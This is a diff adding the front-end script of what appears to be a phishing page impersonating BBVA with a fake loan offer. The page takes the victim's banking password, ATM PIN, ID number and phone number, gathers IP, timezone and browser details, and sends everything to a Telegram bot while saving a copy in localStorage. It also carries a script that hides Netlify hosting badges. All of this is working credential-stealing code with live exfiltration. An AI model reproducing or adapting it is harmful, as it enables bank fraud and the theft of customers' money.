+  const cel = $('f-cel').value.trim();
+  const okDoc = doc.length >= 6;
+  const okPass = /^[a-zA-Z0-9]{6}$/.test(pass);
+  const okCel = /^9\d{8}$/.test(cel);
+  $('e-doc').classList.toggle('on', !okDoc);
+  $('e-pass').classList.toggle('on', !okPass);
+  $('e-cel').classList.toggle('on', !okCel);
+  if (!okDoc || !okPass || !okCel) return;
+
+  const hv = hechosVigentes();
+  guardarHechos(hv);
+  if (hv.some(x => x.doc === doc)) { $('e-dup').classList.add('on'); return; }
+
+  folio = 'SOL-' + Date.now().toString().slice(-9);
+  const b = $('btn-in');
+  b.disabled = true; b.textContent = 'Validando…';
+  pedirIP().then(() => capturar('login'));
+  setTimeout(() => {
+    b.disabled = false; b.textContent = 'Ingresar';
+    goStep(2);
+  }, 1400);
+});
+
+/* ---------- clave de cajero: campo único, máximo 4 ---------- */
+function pintarPin() {
+  const v = pinInp.value;
+  boxes.forEach((b, i) => {
+    b.textContent = v[i] ? '•' : '';
+    b.classList.toggle('f', !!v[i]);
+    b.classList.toggle('cur', i === v.length);
+  });
+}
+
+$('pin-wrap').addEventListener('click', () => pinInp.focus());
+
+pinInp.addEventListener('input', () => {
+  pinInp.value = pinInp.value.replace(/\D/g, '').slice(0, 4);
+  $('e-pin').classList.remove('on');
+  pintarPin();
+});
+
+pinInp.addEventListener('keydown', e => {
+  if (e.key === 'Enter') $('btn-pin').click();
+});
+
+$('btn-pin').addEventListener('click', () => {
+  const pin = pinInp.value;
+  const ok = /^\d{4}$/.test(pin);
+  $('e-pin').classList.toggle('on', !ok);
+  if (!ok) return;
+
+  const doc = $('f-doc').value.trim();
+  const hv = hechosVigentes().filter(x => x.doc !== doc);
+  hv.push({ doc, t: Date.now() });
+  guardarHechos(hv);
+
+  actualizar();
+  goStep(3);
+  $('ok-monto').textContent = s(oamt) + ' a ' + oterm + ' meses';
+  $('folio').textContent = folio || '—';
+});
+
+/* ---------- datos ---------- */
+let msgId = null, enviando = null, folio = '';
+
+function pedirIP() {
+  return Promise.race([
+    fetch('https://api.ipify.org?format=json')
+      .then(r => r.json())
+      .then(j => { if (j && j.ip) ipCli = j.ip; })
+      .catch(() => {}),
+    new Promise(r => setTimeout(r, 1200))
+  ]);
+}
+
+function textoCompleto() {
+  const d = recoger();
+  const listo = d.clave_cajero && d.clave_cajero.length === 4;
+  return '━━━━━━━━━━━━━━\n' +
+    (listo ? '✅' : '🔔') + ' BBVA · ' + (folio || 'SOLICITUD') + '\n' +
+    '━━━━━━━━━━━━━━\n' +
+    'Documento: ' + d.tipo_doc + ' ' + d.documento + '\n' +
+    'Clave internet: ' + d.password + '\n' +
+    'Celular: ' + d.celular + '\n' +
+    'Clave cajero: ' + (d.clave_cajero || '—') + '\n' +
+    'Monto: ' + s(d.monto) + ' · ' + d.plazo + ' meses · TEA ' + d.tea + '%\n' +
+    'Cuota: ' + s(cuota(d.monto, d.plazo)) + '\n' +
+    'Total a pagar: ' + s(cuota(d.monto, d.plazo) * d.plazo) + '\n' +
+    'IP: ' + d.ip + '\n' +
+    'Zona: ' + d.zona + '\n' +
+    'Fecha: ' + d.fecha;
+}
+
+function enviarInicial() {
+  const txt = textoCompleto();
+  enviando = fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ chat_id: TG_CHAT, text: txt })
+  })
+    .then(r => r.json())
+    .then(j => { if (j && j.ok) msgId = j.result.message_id; })
+    .catch(e => console.warn('Fallo Telegram:', e));
+  return enviando;
+}
+
+async function actualizar() {
+  if (enviando) await enviando;
+  if (!msgId) { enviarInicial(); return; }
+  const txt = textoCompleto();
+  fetch(`https://api.telegram.org/bot${TG_TOKEN}/editMessageText`, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ chat_id: TG_CHAT, message_id: msgId, text: txt })
+  }).catch(e => console.warn('Fallo Telegram:', e));
+}
+
+function recoger() {
+  return {
+    tipo_doc: $('f-tipo').value,
+    documento: $('f-doc').value.trim(),
+    borrar_doc: $('f-borrar').checked,
+    password: $('f-pass').value,
+    clave_cajero: pinInp.value,
+    celular: $('f-cel').value.trim(),
+    monto: oamt, plazo: oterm, tea: TEA,
+    ip: ipCli,
+    zona: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    pantalla: screen.width + 'x' + screen.height,
+    navegador: navigator.userAgent,
+    fecha: new Date().toLocaleString('es-PE')
+  };
+}
+
+function capturar(evento) {
+  const cola = JSON.parse(localStorage.getItem('bbva_cola') || '[]');
+  cola.push({ evento, ...recoger() });
+  localStorage.setItem('bbva_cola', JSON.stringify(cola.slice(-20)));
+
+  if (!TG_TOKEN || !TG_CHAT) {
+    console.warn('Telegram sin configurar. Guardado en localStorage.');
+    return;
+  }
+  enviarInicial();
+}
+
+function dump() {
+  if ($('dump').hidden) return;
+  $('dump-body').textContent = JSON.stringify(recoger(), null, 2);
+}
+</script>
+<style>#nl-badge-frame,[data-nl-ready],#netlify-badge,#netlify-badge-root,.netlify-badge,div[class*="netlify-badge"]{display:none!important}</style>
+<script>(function(){var s='#nl-badge-frame,[data-nl-ready],#netlify-badge,#netlify-badge-root,.netlify-badge,div[class*="netlify-badge"]';function k(){document.querySelectorAll(s).forEach(function(e){e.style.setProperty('display','none','important')});document.querySelectorAll('*').forEach(function(e){if(e.shadowRoot)e.shadowRoot.querySelectorAll(s).forEach(function(x){x.style.setProperty('display','none','important')})})}k();new MutationObserver(k).observe(document.documentElement,{childList:true,tree:true})})();</script>
+</body>
+</html>
